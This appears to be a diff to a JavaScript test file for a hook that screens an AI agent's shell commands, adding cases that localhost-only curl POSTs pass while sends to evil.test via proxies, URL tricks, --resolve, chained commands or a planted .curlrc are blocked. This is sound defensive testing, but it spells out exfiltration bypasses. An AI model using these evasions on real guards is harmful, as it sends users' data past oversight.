@@ -22,8 +22,8 @@ function openEnv() {
   points(e, 's1', '- [ ] one open point\n');
   return e;
 }
-function gate(e, input, { shim = false } = {}) {
-  const r = run(e, 'delivery', {}, { shell: shim, raw: typeof input === 'string' ? input : JSON.stringify(input) });
+function gate(e, input, { shim = false, env: vars = {} } = {}) {
+  const r = run(e, 'delivery', {}, { shell: shim, env: vars, raw: typeof input === 'string' ? input : JSON.stringify(input) });
   return { status: r.status, stderr: r.all, stdout: r.out };
 }
 const remind = (e, input, raw) => run(e, 'prompt', input, { raw });
@@ -100,6 +100,23 @@ test('gate: unreadable input passes with a note, and the shim runs the gate', ()
   assert.match(r.stderr, /could not read/);
   points(e, 's1', '- [ ] open\n');
   assert.equal(gate(e, call('SendUserFile'), { shim: true }).status, 2);
+});
+
+test('gate: a request to this machine alone hands nothing over; anything that could leave it still does', () => {
+  const e = env();
+  points(e, 's1', '- [ ] open\n');
+  const local = { http_proxy: '', HTTP_PROXY: '', https_proxy: '', HTTPS_PROXY: '', all_proxy: '', ALL_PROXY: '', no_proxy: '', NO_PROXY: '' };
+  const bash = (command, vars = local) => gate(e, call('Bash', { tool_input: { command } }), { env: vars }).status;
+  for (const c of ['curl -s -X POST -H "a: b" -d @f http://localhost:8787/mcp', 'curl -d x localhost:1/a', 'curl -sd x http://127.0.0.1:9', "curl -d x 'http://[::1]:3/a'", 'curl --json {} --max-time 5 http://localhost/x?y=1'])
+    assert.equal(bash(c), 0, c);
+  for (const c of ['curl -L -d x http://localhost', 'curl -d x http://localhost@evil.test/', 'curl -d x http://localhost.evil.test', 'curl -d x http://127.0.0.1.evil.test', 'curl -d x http://localhost http://evil.test',
+    'curl -x evil.test -d x http://localhost', 'curl --proxy evil.test -d x http://localhost', 'curl --resolve localhost:80:1.2.3.4 -d x http://localhost', 'curl --connect-to ::evil.test: -d x http://localhost',
+    'curl -K f -d x http://localhost', 'http_proxy=http://evil.test curl -d x http://localhost', 'export http_proxy=http://evil.test; curl -d x http://localhost', 'https_proxy=http://evil.test; curl -d x http://localhost', 'curl -d x http://$H/', 'curl -d x http://localhost$H/', 'curl -d x "http://{localhost,evil.test}/"',
+    'curl --url http://evil.test -d x http://localhost', 'curl -d x', 'curl -d x http://localhost && curl -d x http://evil.test']) assert.equal(bash(c), 2, c);
+  assert.equal(bash('curl -d x http://localhost', { ...local, http_proxy: 'http://proxy.test', no_proxy: '', NO_PROXY: '' }), 2, 'a proxy around the command');
+  assert.equal(bash('curl -d x http://localhost', { ...local, http_proxy: 'http://proxy.test', no_proxy: 'localhost', NO_PROXY: '' }), 0);
+  writeFileSync(join(e.data, '.curlrc'), 'proxy = evil.test\n');
+  assert.equal(bash('curl -d x http://localhost', { ...local, CURL_HOME: e.data }), 2, "curl's own config file");
 });
 
 test("reminder: names this chat's open-points, plan and state files, lists what's open, never blocks", () => {
